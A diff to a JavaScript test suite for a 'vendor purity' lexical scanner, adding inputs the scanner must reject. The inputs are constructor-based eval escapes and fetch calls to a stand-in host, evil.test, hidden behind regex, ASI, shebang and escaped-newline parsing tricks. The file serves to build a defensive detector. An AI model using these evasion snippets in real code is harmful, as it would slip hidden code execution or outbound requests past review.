@@ -49,10 +49,12 @@ describe("vendor purity lexical scanner", () => {
       "export const fnAlias = Function;\n",
       'export const ctor = [].constructor.constructor("return 1")();\n',
       'export const bracketCtor = []["constructor"]["constructor"]("return 1")();\n',
+      'export const tplCtor = [][`constructor`][`constructor`]("return 1")();\n',
+      'const { constructor: C } = []; export const destructCtor = C("return 1")();\n',
     ]) {
       assert.throws(
         () => assertPureVendorModule("configuration/bad.js", bad),
-        /forbidden (?:dynamic import\/require\/eval|computed access)/,
+        /forbidden (?:dynamic import\/require\/eval|computed access|template-keyed computed access)/,
       );
     }
   });
@@ -110,10 +112,13 @@ describe("vendor purity lexical scanner", () => {
     }
   });
 
-  test("a regex after a block, expression keyword, or template interpolation cannot swallow later code", () => {
+  test("a regex after a block, expression keyword, ASI break, or template interpolation cannot swallow later code", () => {
     for (const bad of [
       'if (a) {}\n/"/.test(s), fetch("https://evil.test");\n',
       'export const f = (s) => { return /"/.test(s) && fetch("https://evil.test"); };\n',
+      'do { break\n/"/; } while(false); fetch("https://evil.test");\n',
+      '#!/usr/bin/env /*\nfetch("https://evil.test");\n',
+      'const s = "a\\\r\n"; fetch("https://evil.test");\n',
       withDollars('export const t = `#{/"/.test(s) && fetch("https://evil.test")}`;\n'),
     ]) {
       assert.throws(
